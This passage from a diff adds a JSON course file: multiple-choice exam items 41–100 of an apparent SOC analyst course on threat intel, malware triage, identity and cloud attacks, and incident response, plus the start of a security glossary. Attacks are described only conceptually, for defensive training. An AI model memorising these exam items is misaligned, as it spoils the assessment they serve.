+          "What the attacker collected",
+          "Log clearing, LOLBin abuse, obfuscation, timestomping, AV disabling",
+          "Who they emailed",
+          "How they got in initially"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q041",
+        "n": 41,
+        "topic": "MITRE ATT&CK",
+        "q": "ATT&CK technique IDs in escalation reports are valuable because…",
+        "options": [
+          "They are shorter to type",
+          "They replace explanations",
+          "They impress executives",
+          "They are a precise shared language any SOC/vendor/auditor understands"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q042",
+        "n": 42,
+        "topic": "MITRE ATT&CK",
+        "q": "Data Staged / Collection techniques in an intrusion should prompt you to check…",
+        "options": [
+          "Printer queues",
+          "User wallpaper changes",
+          "The firewall rule count",
+          "What data was aggregated, where it was staged (archives, temp dirs), and where it went next"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q043",
+        "n": 43,
+        "topic": "MITRE ATT&CK",
+        "q": "A red team report lists techniques your SIEM never fired on. The correct output is…",
+        "options": [
+          "Firing the detection engineer",
+          "A detection backlog: new rules (with the test as unit test), logging-gap tickets, or documented risk acceptance",
+          "A note that red team cheated",
+          "Blocking the red team VLAN"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q044",
+        "n": 44,
+        "topic": "MITRE ATT&CK",
+        "q": "Which statement about mapping is WRONG?",
+        "options": [
+          "Map observed behavior with evidence",
+          "Procedures are the actor-specific layer",
+          "One event can realize multiple techniques",
+          "Technique IDs replace the need for evidence"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q045",
+        "n": 45,
+        "topic": "Threat Intel",
+        "q": "The three levels of the intelligence pyramid are…",
+        "options": [
+          "Hashes, IPs, domains",
+          "Free, paid, government",
+          "Strategic (who/why), operational (campaigns/TTPs), tactical (IOCs)",
+          "Open, closed, secret"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q046",
+        "n": 46,
+        "topic": "Threat Intel",
+        "q": "Why do TTP-based detections outlast IOC-based ones?",
+        "options": [
+          "IOCs are illegal",
+          "TTPs are easier to write",
+          "Attackers can trivially rotate IOCs but must retrain and retool to change TTPs",
+          "Vendors forbid IOC use"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q047",
+        "n": 47,
+        "topic": "Threat Intel",
+        "q": "IOC decay means…",
+        "options": [
+          "Hashes expire legally",
+          "Feeds get cheaper over time",
+          "Indicators age into false positives as attackers rotate infrastructure and IPs get reassigned to innocents",
+          "Intel is only valid for 24 hours"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q048",
+        "n": 48,
+        "topic": "Threat Intel",
+        "q": "A feed-supplied IP IOC that is 8 months old should be…",
+        "options": [
+          "Re-validated before blocking — aged IPs are often innocent reassignments",
+          "Escalated to the CEO",
+          "Ignored forever",
+          "Blocked immediately"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q049",
+        "n": 49,
+        "topic": "Threat Intel",
+        "q": "Attribution in vendor reports should be treated as…",
+        "options": [
+          "Probabilistic and political — copy the TTPs, cite the attribution",
+          "Settled fact",
+          "Legal proof for prosecution",
+          "Irrelevant to response"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q050",
+        "n": 50,
+        "topic": "Threat Intel",
+        "q": "STIX and TAXII are…",
+        "options": [
+          "The standard format and transport for machine-readable threat intel exchange",
+          "Incident response frameworks",
+          "Firewall protocols",
+          "SIEM query languages"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q051",
+        "n": 51,
+        "topic": "Threat Intel",
+        "q": "Your own incident data is described as the best intel source because…",
+        "options": [
+          "It is ground truth about who actually attacks you, with your telemetry as evidence",
+          "It is free of bias",
+          "It is the largest volume",
+          "Vendors cannot access it"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q052",
+        "n": 52,
+        "topic": "Threat Intel",
+        "q": "The operational test of any intel feed is…",
+        "options": [
+          "Its price per gigabyte",
+          "Its logo quality",
+          "How many IOCs it ships",
+          "Did it change a decision (block, hunt, patch) within its lifetime?"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q053",
+        "n": 53,
+        "topic": "Threat Intel",
+        "q": "A campaign report says \"Actor X uses scheduled tasks + cloud-storage exfil\". The immediate L2 action is…",
+        "options": [
+          "Wait for an alert",
+          "Turn the TTPs into hunt questions against your own telemetry",
+          "Patch all servers",
+          "Buy the vendor's product"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q054",
+        "n": 54,
+        "topic": "Threat Intel",
+        "q": "Confidence scoring of an IOC typically considers…",
+        "options": [
+          "Its length",
+          "The color of the dashboard",
+          "Source count and corroboration, first/last seen, association quality, age",
+          "Alphabetical order"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q055",
+        "n": 55,
+        "topic": "Malware Triage",
+        "q": "The five L2 malware-triage questions are what, does, from where, where else, and…",
+        "options": [
+          "What IOCs do we extract (domains, IPs, mutexes, JA3)?",
+          "Who wrote it",
+          "What is the binary size?",
+          "Which antivirus is installed?"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q056",
+        "n": 56,
+        "topic": "Malware Triage",
+        "q": "Hunting only by the caught hash is insufficient because…",
+        "options": [
+          "Hashes are case-sensitive",
+          "SIEM cannot store hashes",
+          "Hashes are too long",
+          "Each rebuild/stage produces new hashes — hunt the neighboring stages and behaviors"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q057",
+        "n": 57,
+        "topic": "Malware Triage",
+        "q": "A \"fileless\" attack primarily evades…",
+        "options": [
+          "Email gateways",
+          "File-based detection — execution lives in memory via PowerShell/.NET/injection",
+          "Log retention",
+          "Network monitoring"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q058",
+        "n": 58,
+        "topic": "Malware Triage",
+        "q": "A quiet sandbox detonation means…",
+        "options": [
+          "Nothing certain — modern malware detects sandboxes (VM checks, sleeps, geofences); corroborate with TI and statics",
+          "The sandbox failed",
+          "The sample is safe",
+          "The malware is dead"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q059",
+        "n": 59,
+        "topic": "Malware Triage",
+        "q": "Mutexes extracted from malware are useful because…",
+        "options": [
+          "They encrypt C2",
+          "They are funny names",
+          "They are checkable on endpoints to scope infections without file hashes",
+          "They are in every log"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q060",
+        "n": 60,
+        "topic": "Malware Triage",
+        "q": "Identifying malware as an infostealer (vs a RAT) changes response mainly because…",
+        "options": [
+          "Stealers mean credential/session resets everywhere; RATs mean rebuild + C2 blocking",
+          "Stealers are harmless",
+          "Stealers only target phones",
+          "RATs cannot be removed"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q061",
+        "n": 61,
+        "topic": "Malware Triage",
+        "q": "For suspected ransomware mid-encryption, the first action is…",
+        "options": [
+          "Pay the ransom",
+          "Reboot the machines",
+          "Network isolation of affected hosts — stop the spread before preserving",
+          "Full disk image"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q062",
+        "n": 62,
+        "topic": "Malware Triage",
+        "q": "The \"double\" in double extortion implies SOC teams must additionally…",
+        "options": [
+          "Investigate exfiltration scope (what left, where to) — not just encryption/restore",
+          "Monitor two C2s",
+          "Decrypt twice",
+          "Buy two decryption keys"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q063",
+        "n": 63,
+        "topic": "Malware Triage",
+        "q": "High entropy + few imports in a PE file indicates…",
+        "options": [
+          "A packed/compressed payload — static strings will mislead until unpacked",
+          "A signed Microsoft binary",
+          "A corrupted file",
+          "A .NET web app"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q064",
+        "n": 64,
+        "topic": "Malware Triage",
+        "q": "The most operationally valuable output of C2 analysis is…",
+        "options": [
+          "The malware's icon",
+          "The C2 protocol details: domains, URI patterns, keys, request grammar — converted into detections",
+          "A 40-page essay",
+          "A list of antivirus vendors"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q065",
+        "n": 65,
+        "topic": "Identity Attacks",
+        "q": "Kerberoasting works because…",
+        "options": [
+          "It bypasses firewalls",
+          "Domain admins approve requests",
+          "Any authenticated user can request service tickets whose keys derive from service-account passwords — crackable offline",
+          "Kerberos tickets never expire"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q066",
+        "n": 66,
+        "topic": "Identity Attacks",
+        "q": "A golden ticket is forged using…",
+        "options": [
+          "The KRBTGT account hash — persisting until KRBTGT is reset twice",
+          "The firewall config",
+          "A stolen SSL certificate",
+          "The user's password hash"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q067",
+        "n": 67,
+        "topic": "Identity Attacks",
+        "q": "DCSync is dangerous because it…",
+        "options": [
+          "Only affects email",
+          "Syncs files faster",
+          "Disables the firewall",
+          "Impersonates domain-controller replication to dump the entire credential database"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q068",
+        "n": 68,
+        "topic": "Identity Attacks",
+        "q": "\"Pass-the-hash\" works because…",
+        "options": [
+          "Hashes are sent in email",
+          "Windows accepts authentication with the NTLM hash itself — no password required",
+          "Passwords are always weak",
+          "Kerberos is disabled"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q069",
+        "n": 69,
+        "topic": "Identity Attacks",
+        "q": "Resetting a compromised password WITHOUT revoking sessions fails because…",
+        "options": [
+          "Passwords sync slowly",
+          "Active sessions/tokens survive the reset — the attacker keeps riding them",
+          "Kerberos forbids it",
+          "It is against policy"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q070",
+        "n": 70,
+        "topic": "Identity Attacks",
+        "q": "Impossible travel authenticated by session cookie (no password/MFA challenge) points to…",
+        "options": [
+          "A VPN misconfiguration",
+          "Scheduled batch jobs",
+          "A GPS spoofing app",
+          "Infostealer cookie theft — hunt the endpoint for the stealer infection"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q071",
+        "n": 71,
+        "topic": "Identity Attacks",
+        "q": "MFA push fatigue defeats…",
+        "options": [
+          "Push-based MFA (spam approvals until the user taps yes)",
+          "Certificate pinning",
+          "FIDO2 keys",
+          "Password managers"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q072",
+        "n": 72,
+        "topic": "Identity Attacks",
+        "q": "AiTM phishing pages (Evilginx-class) harvest…",
+        "options": [
+          "Only the password",
+          "DNS records",
+          "Cookies from the attacker's own browser",
+          "Both credentials AND the authenticated session token — MFA is bypassed entirely"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q073",
+        "n": 73,
+        "topic": "Identity Attacks",
+        "q": "A service principal granted Mail.Read + Files.Read.All by a user is…",
+        "options": [
+          "Normal SSO behavior",
+          "High-risk consent — potential OAuth consent phishing enabling mailbox/file access",
+          "A Windows update",
+          "A firewall rule"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q074",
+        "n": 74,
+        "topic": "Identity Attacks",
+        "q": "Sign-in logs show a privileged account logging in from a hosting-ASN in a new country on a new device. The investigation priority is…",
+        "options": [
+          "Disable the entire tenant",
+          "Close as user travel",
+          "Wait for more evidence",
+          "Determine auth method + device fingerprint vs known baseline; assume session/credential theft for privileged accounts"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q075",
+        "n": 75,
+        "topic": "Identity Attacks",
+        "q": "After evicting an attacker from an identity, the scoping step is…",
+        "options": [
+          "Audit what the identity touched while owned: mail, files, admin actions — that is the breach scope",
+          "Delete the account",
+          "Change the logo",
+          "Reinstall the SIEM"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q076",
+        "n": 76,
+        "topic": "Identity Attacks",
+        "q": "Which detection anchors on Kerberoasting?",
+        "options": [
+          "EID 1102",
+          "EID 4625 storms",
+          "EID 4769 with RC4 encryption for service accounts",
+          "EID 7045"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q077",
+        "n": 77,
+        "topic": "Cloud Security",
+        "q": "AWS CloudTrail records…",
+        "options": [
+          "Only logins",
+          "Only S3 reads",
+          "Network packets",
+          "Every API call: who, from where, what action on which resource"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q078",
+        "n": 78,
+        "topic": "Cloud Security",
+        "q": "A CloudTrail `StopLogging` or trail deletion event is…",
+        "options": [
+          "A billing event",
+          "Routine maintenance",
+          "Page-worthy by itself — attackers disable the camera before acting",
+          "An S3 replication event"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q079",
+        "n": 79,
+        "topic": "Cloud Security",
+        "q": "The most common cloud compromise vector is…",
+        "options": [
+          "Physical datacenter access",
+          "Hypervisor escapes",
+          "Leaked/stolen credentials (API keys, tokens) — identity is the new perimeter",
+          "Quantum attacks"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q080",
+        "n": 80,
+        "topic": "Cloud Security",
+        "q": "`CreateAccessKey` + `AttachUserPolicy` on a quiet account is a classic…",
+        "options": [
+          "Auto-scaling event",
+          "Persistence pattern — new credentials and rights for the attacker",
+          "Billing alarm",
+          "Password rotation"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q081",
+        "n": 81,
+        "topic": "Cloud Security",
+        "q": "When containing leaked AWS access keys, best practice is…",
+        "options": [
+          "Delete immediately",
+          "Ignore — they expire",
+          "Deactivate first (preserving evidence and deny), then rotate/delete",
+          "Email the key to the attacker"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q082",
+        "n": 82,
+        "topic": "Cloud Security",
+        "q": "A bucket policy with `\"Principal\": \"*\"` means…",
+        "options": [
+          "MFA required",
+          "Cross-region replication",
+          "Public access — anyone on the internet can read (or write)",
+          "Encrypted storage"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q083",
+        "n": 83,
+        "topic": "Cloud Security",
+        "q": "Entra ID service principals with newly granted broad API permissions should be reviewed for…",
+        "options": [
+          "Consent phishing / tenant-wide data access abuse",
+          "License compliance",
+          "Timezone settings",
+          "Printer drivers"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q084",
+        "n": 84,
+        "topic": "Cloud Security",
+        "q": "Cryptojacking in cloud manifests as…",
+        "options": [
+          "Unexpected compute instances (often GPU) launched by stolen credentials",
+          "DNS tunneling",
+          "Email storms",
+          "Certificate expiry"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q085",
+        "n": 85,
+        "topic": "Cloud Security",
+        "q": "Investigating a cloud identity incident starts by establishing…",
+        "options": [
+          "The victim's org chart",
+          "The identity's legitimate baseline — what SHOULD this principal do (policy) vs what the logs show it doing",
+          "The cloud provider's stock price",
+          "VPN firmware versions"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q086",
+        "n": 86,
+        "topic": "Cloud Security",
+        "q": "In the shared responsibility model, the customer (not the provider) is responsible for…",
+        "options": [
+          "Hardware replacement",
+          "Datacenter power",
+          "Fiber runs between buildings",
+          "Identity configuration, permissions, and monitoring of cloud resources"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q087",
+        "n": 87,
+        "topic": "Vulnerability Mgmt",
+        "q": "The correct prioritization order among KEV, EPSS and CVSS is…",
+        "options": [
+          "Alphabetical",
+          "CVSS > EPSS > KEV",
+          "KEV > high EPSS > high CVSS on exposed assets",
+          "Newest CVE first"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q088",
+        "n": 88,
+        "topic": "Vulnerability Mgmt",
+        "q": "A CVSS 9.8 on an unreachable internal test VM vs a KEV 7.5 on an internet-facing exchange server — which first?",
+        "options": [
+          "The KEV 7.5 — actively exploited and exposed",
+          "The 9.8 — bigger number",
+          "Both equally",
+          "Neither — wait for patch Tuesday"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q089",
+        "n": 89,
+        "topic": "Vulnerability Mgmt",
+        "q": "EPSS tells you…",
+        "options": [
+          "The vendor's revenue",
+          "The probability a vulnerability is exploited in the wild within ~30 days",
+          "The patch size",
+          "The CVSS score of a CVE"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q090",
+        "n": 90,
+        "topic": "Vulnerability Mgmt",
+        "q": "The same CVE matters differently on an internet-facing server vs an isolated lab because of…",
+        "options": [
+          "Licensing",
+          "Hardware age",
+          "Timezone",
+          "Exposure — reachable attack surface multiplies exploitability"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q091",
+        "n": 91,
+        "topic": "Vulnerability Mgmt",
+        "q": "After CONFIRMED exploitation of a CVE (not just patching), the response becomes…",
+        "options": [
+          "A metrics update",
+          "An incident: contain, hunt the exploit signatures fleet-wide, assume persistence until disproven",
+          "Patch and close",
+          "A ticket to facilities"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q092",
+        "n": 92,
+        "topic": "Vulnerability Mgmt",
+        "q": "A zero-day lands with no patch available. The SOC response is…",
+        "options": [
+          "Inventory exposure urgently, apply mitigations (WAF rules, feature disable, blocks), hunt retroactively for pre-disclosure use",
+          "Disable logging to reduce noise",
+          "Wait for the vendor",
+          "Reboot everything"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q093",
+        "n": 93,
+        "topic": "Vulnerability Mgmt",
+        "q": "The L2 contribution to vulnerability programs that SOCs most value is…",
+        "options": [
+          "Running scanners louder",
+          "Renaming tickets",
+          "Reporting detection coverage: \"if someone exploits this, do we alert?\"",
+          "Patching servers yourself"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q094",
+        "n": 94,
+        "topic": "Vulnerability Mgmt",
+        "q": "Authenticated vs unauthenticated scanning differences matter because…",
+        "options": [
+          "They use different ports",
+          "One is illegal",
+          "Unauthenticated scans miss software only visible after login, causing false \"patched\" impressions",
+          "Scanners cannot be authenticated"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q095",
+        "n": 95,
+        "topic": "Containment & IR",
+        "q": "The default containment choice preserving the most evidence is…",
+        "options": [
+          "Power-off",
+          "Deleting the malicious files",
+          "Network isolation (EDR containment / switch port / security group)",
+          "Account deletion"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q096",
+        "n": 96,
+        "topic": "Containment & IR",
+        "q": "The industry-standard answer for compromised ENDPOINTS is…",
+        "options": [
+          "Format only the C drive",
+          "Clean with antivirus and monitor",
+          "Rebuild (reimage) — the cost of a missed implant exceeds the rebuild hour",
+          "Rename the host"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q097",
+        "n": 97,
+        "topic": "Containment & IR",
+        "q": "The eradication exit question is…",
+        "options": [
+          "\"Is the ticket old enough to auto-close?\"",
+          "\"Is the service back up?\"",
+          "\"If the attacker still had their stolen key, could they get back in?\"",
+          "\"Has the CEO been briefed?\""
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q098",
+        "n": 98,
+        "topic": "Containment & IR",
+        "q": "Recovery formally ends when…",
+        "options": [
+          "Services are restored",
+          "The recurrence watch period expires clean under heightened monitoring",
+          "The retro is held",
+          "The report is filed"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q099",
+        "n": 99,
+        "topic": "Containment & IR",
+        "q": "A high-quality incident timeline entry includes…",
+        "options": [
+          "UTC timestamp + event + evidence source + confidence level",
+          "The ticket color",
+          "Just the date",
+          "The analyst's opinion"
+        ]
+      },
+      {
+        "sourceId": "SOC-201/exam/medium/q100",
+        "n": 100,
+        "topic": "Containment & IR",
+        "q": "During a major incident, the communication rule is…",
+        "options": [
+          "Communicate only by DM",
+          "Silence until fully solved",
+          "Fixed cadence updates even if \"no change, still scoping, next update at HH:MM\"",
+          "Only good news"
+        ]
+      }
+    ]
+  },
+  "glossary": {
+    "sourceId": "academy/field-glossary",
+    "note": "Shared Academy-wide Field Glossary (academy-glossary.ts) — attached to the Academy as a whole; included in every course book so each book is self-contained.",
+    "terms": [
+      {
+        "sourceId": "academy/glossary/1",
+        "term": "SOC",
+        "def": "Security Operations Center — the team + platform that monitors, detects, triages and responds to threats 24/7."
+      },
+      {
+        "sourceId": "academy/glossary/2",
+        "term": "MTTD",
+        "def": "Mean Time To Detect — average time from compromise to detection. The metric a SOC exists to shrink."
+      },
+      {
+        "sourceId": "academy/glossary/3",
+        "term": "MTTR",
+        "def": "Mean Time To Respond/Resolve — average time from detection to containment/closure."
+      },
+      {
+        "sourceId": "academy/glossary/4",
+        "term": "Dwell time",
+        "def": "How long an attacker operates undetected. Global average is measured in days/weeks; elite SOCs push it to hours."
+      },
+      {
+        "sourceId": "academy/glossary/5",
+        "term": "True Positive (TP)",
+        "def": "The detected behavior is malicious and real."
+      },
+      {
+        "sourceId": "academy/glossary/6",
+        "term": "False Positive (FP)",
+        "def": "The detection misfired on legitimate activity. FP reason codes feed detection tuning."
+      },
+      {
+        "sourceId": "academy/glossary/7",
+        "term": "Benign True Positive (BTP)",
+        "def": "The behavior happened but is authorized (pentest, scanner, new tooling) — still documented."
+      },
+      {
+        "sourceId": "academy/glossary/8",
+        "term": "Severity vs Priority",
+        "def": "Severity = how bad if true. Priority = what you do about it now (severity × asset value × confidence)."
+      },
+      {
+        "sourceId": "academy/glossary/9",
+        "term": "CIA triad",
+        "def": "Confidentiality, Integrity, Availability — the three properties security protects."
+      },
+      {
+        "sourceId": "academy/glossary/10",
+        "term": "Defense in depth",
+        "def": "Layered controls so a single failure is not a breach: network, endpoint, identity, data, monitoring."
+      },
+      {
+        "sourceId": "academy/glossary/11",
+        "term": "Least privilege",
+        "def": "Every identity gets the minimum access needed — the principle that limits blast radius of any compromise."
+      },
+      {
+        "sourceId": "academy/glossary/12",
+        "term": "SIEM",
+        "def": "Security Information & Event Management — centralized log collection, correlation, search and alerting (Splunk, Sentinel, Elastic)."
+      },
+      {
+        "sourceId": "academy/glossary/13",
+        "term": "SOAR",
+        "def": "Security Orchestration, Automation & Response — playbook automation across tools: enrichment, containment actions, approval gates."
+      },
+      {
+        "sourceId": "academy/glossary/14",
+        "term": "EDR / XDR",
+        "def": "Endpoint (Extended) Detection & Response — endpoint telemetry plus response actions (isolate, quarantine, collect)."
+      },
+      {
+        "sourceId": "academy/glossary/15",
+        "term": "NDR",
+        "def": "Network Detection & Response — network-derived detection (Zeek-style analytics, metadata, sometimes full packet)."
+      },
+      {
+        "sourceId": "academy/glossary/16",
+        "term": "UEBA / UBA",
+        "def": "User & Entity Behavior Analytics — per-entity baselines flagging deviations (first-seen, rarity, statistical outliers)."
+      },
+      {
+        "sourceId": "academy/glossary/17",
+        "term": "Sysmon",
+        "def": "Free Microsoft driver providing rich Windows telemetry: process creation with command lines, network connections, LSASS access, DNS per process."
+      },
+      {
+        "sourceId": "academy/glossary/18",
+        "term": "pcap",
+        "def": "Packet capture — raw network traffic recording. Ground truth for what actually crossed the wire; retention is usually short."
+      },
+      {
+        "sourceId": "academy/glossary/19",
+        "term": "Zeek",
+        "def": "Network analysis framework producing structured metadata logs (conn, dns, http, ssl, files) from live or captured traffic."
+      },
+      {
+        "sourceId": "academy/glossary/20",
+        "term": "CEF / LEEF",
+        "def": "Common Event Format / Log Event Extended Format — structured syslog formats used by security appliances."
+      },
+      {
+        "sourceId": "academy/glossary/21",
+        "term": "DLP",
+        "def": "Data Loss Prevention — endpoint/network/CASB controls detecting and blocking sensitive-data egress."
+      },
+      {
+        "sourceId": "academy/glossary/22",
+        "term": "CASB",
+        "def": "Cloud Access Security Broker — visibility and policy for SaaS usage; API mode sees what happened in the tenant."
+      },
+      {
+        "sourceId": "academy/glossary/23",
+        "term": "RFC 1918",
+        "def": "Private IP space: 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16. First triage reflex: is source internal or external?"
+      },
+      {
+        "sourceId": "academy/glossary/24",
+        "term": "NAT",
+        "def": "Network Address Translation — many hosts share one public IP; always request pre-NAT addresses in logs."
+      },
+      {
+        "sourceId": "academy/glossary/25",
+        "term": "JA3 / JA4",
+        "def": "TLS client/server fingerprint of the handshake — identifies the client library. Malware ≠ browser fingerprint."
+      },
+      {
+        "sourceId": "academy/glossary/26",
+        "term": "SNI",
+        "def": "Server Name Indication — the hostname in the TLS ClientHello; leaks the destination despite encryption."
+      },
+      {
+        "sourceId": "academy/glossary/27",
+        "term": "DNS tunneling",
+        "def": "Encoding data inside DNS queries (high-entropy subdomains, TXT records) to exfiltrate through firewalls."
+      },
+      {
+        "sourceId": "academy/glossary/28",
+        "term": "Domain fronting",
+        "def": "Hiding C2 behind a CDN: SNI shows a legitimate domain, Host header routes to attacker infrastructure."
+      },
+      {
+        "sourceId": "academy/glossary/29",
+        "term": "IOC",
+        "def": "Indicator of Compromise — observable artifact (hash, IP, domain, URL, mutex) suggesting compromise."
+      },
+      {
+        "sourceId": "academy/glossary/30",
+        "term": "TTP",
+        "def": "Tactics, Techniques & Procedures — how an adversary operates. TTPs are the durable, hard-to-change layer of threat intel."
+      },
+      {
+        "sourceId": "academy/glossary/31",
+        "term": "C2 (Command & Control)",
+        "def": "The channel compromised hosts use to receive attacker instructions — often HTTP(S) or DNS, hidden in timing and metadata."
+      },
+      {
+        "sourceId": "academy/glossary/32",
+        "term": "Beaconing",
+        "def": "Regular, low-jitter callbacks from an implant. Detected by connection-interval regularity (low coefficient of variation)."
+      },
+      {
+        "sourceId": "academy/glossary/33",
+        "term": "Lateral movement",
+        "def": "Attacker expansion from patient zero to other hosts — SMB, RDP, WinRM, stolen credentials, type-3 logons."
+      },
+      {
+        "sourceId": "academy/glossary/34",
+        "term": "Persistence",
+        "def": "Mechanisms ensuring survival after reboot: Run keys, scheduled tasks, services, WMI subscriptions, SSH keys."
+      },
+      {
+        "sourceId": "academy/glossary/35",
+        "term": "LOLBins",
+        "def": "Living-Off-the-Land binaries — trusted system tools (certutil, mshta, rundll32) abused to download/execute code."
+      },
+      {
+        "sourceId": "academy/glossary/36",
+        "term": "Fileless attack",
+        "def": "Execution in memory (PowerShell, .NET, injection) with minimal disk artifacts — memory forensics is the counter."
+      },
+      {
+        "sourceId": "academy/glossary/37",
+        "term": "Dropper / Loader",
+        "def": "Staged malware: a dropper fetches a loader that unpacks the real payload in memory."
+      },
+      {
+        "sourceId": "academy/glossary/38",
+        "term": "Infostealer",
+        "def": "Malware harvesting browser passwords, cookies and session tokens — powers later session-hijack logins."
+      },
+      {
+        "sourceId": "academy/glossary/39",
+        "term": "Double extortion",
+        "def": "Ransomware that exfiltrates data before encrypting, then threatens both downtime and leak."
+      },
+      {
+        "sourceId": "academy/glossary/40",
+        "term": "BEC",
+        "def": "Business Email Compromise — payment/credential fraud via spoofed or compromised executive mailboxes. No payload required."
+      },
+      {
+        "sourceId": "academy/glossary/41",
+        "term": "Phishing / Spearphishing",
+        "def": "Mass or targeted email fraud delivering links, attachments, or pure social engineering."
+      },
+      {
+        "sourceId": "academy/glossary/42",
+        "term": "Password spraying",
+        "def": "One likely password tried against many accounts — defeats lockout policies and hides in low failure counts."
+      },
+      {
+        "sourceId": "academy/glossary/43",
+        "term": "Brute force",
+        "def": "Many password guesses against one account; visible as authentication failure storms."
+      },
+      {
+        "sourceId": "academy/glossary/44",
+        "term": "Credential stuffing",
+        "def": "Replaying username/password pairs from other breaches against your login endpoints."
+      },
+      {
+        "sourceId": "academy/glossary/45",
+        "term": "Kerberos",
+        "def": "AD ticket-based authentication: KDC issues TGTs; services accept STs. Ticket attacks live here."
+      },
+      {
+        "sourceId": "academy/glossary/46",
+        "term": "Kerberoasting",
+        "def": "Requesting service tickets and cracking them offline — weak service-account passwords fall fast."
+      },
+      {
+        "sourceId": "academy/glossary/47",
+        "term": "Golden ticket",
+        "def": "Forged TGT signed with the KRBTGT account hash — total domain control until KRBTGT is reset twice."
+      },
+      {
+        "sourceId": "academy/glossary/48",
+        "term": "DCSync",
+        "def": "Impersonating DC replication to dump the credential database (mimikatz DCSync)."
+      },
+      {
+        "sourceId": "academy/glossary/49",
+        "term": "Pass-the-hash",
+        "def": "Authenticating with a stolen NTLM hash directly — no password needed; why resets alone do not evict attackers."
+      },
+      {
+        "sourceId": "academy/glossary/50",
+        "term": "Impossible travel",
+        "def": "Two geographically implausible logins in a short window — usually stolen session cookies, VPN exits, or MFA abuse."
+      },
+      {
+        "sourceId": "academy/glossary/51",
+        "term": "MFA fatigue",
+        "def": "Spamming push approvals until a user accepts. Number matching and FIDO2 kill it."
+      },
+      {
+        "sourceId": "academy/glossary/52",
+        "term": "AiTM phishing",
+        "def": "Adversary-in-the-middle proxy pages that harvest passwords AND the authenticated session token."
+      },
+      {
+        "sourceId": "academy/glossary/53",
+        "term": "OAuth consent phishing",
+        "def": "Tricking users into granting a malicious app legitimate API access to their mail/files."
+      },
+      {
+        "sourceId": "academy/glossary/54",
+        "term": "MITRE ATT&CK",
+        "def": "Knowledge base of adversary tactics & techniques — the shared language for detection coverage and adversary emulation."
+      },
+      {
+        "sourceId": "academy/glossary/55",
+        "term": "Pyramid of Pain",
+        "def": "Ranking of indicators by attacker pain when blocked: hashes (trivial) → TTPs (agonizing). Hunt behavior, not just IOCs."
+      },
+      {
+        "sourceId": "academy/glossary/56",
+        "term": "STIX / TAXII",
+        "def": "Standard formats/transport for machine-readable threat intel exchange."
+      },
+      {
+        "sourceId": "academy/glossary/57",
+        "term": "Kill chain",
+        "def": "Lockheed Martin intrusion phases: recon → weaponize → deliver → exploit → install → C2 → actions on objectives."
+      },
+      {
+        "sourceId": "academy/glossary/58",
+        "term": "CVE / CVSS",
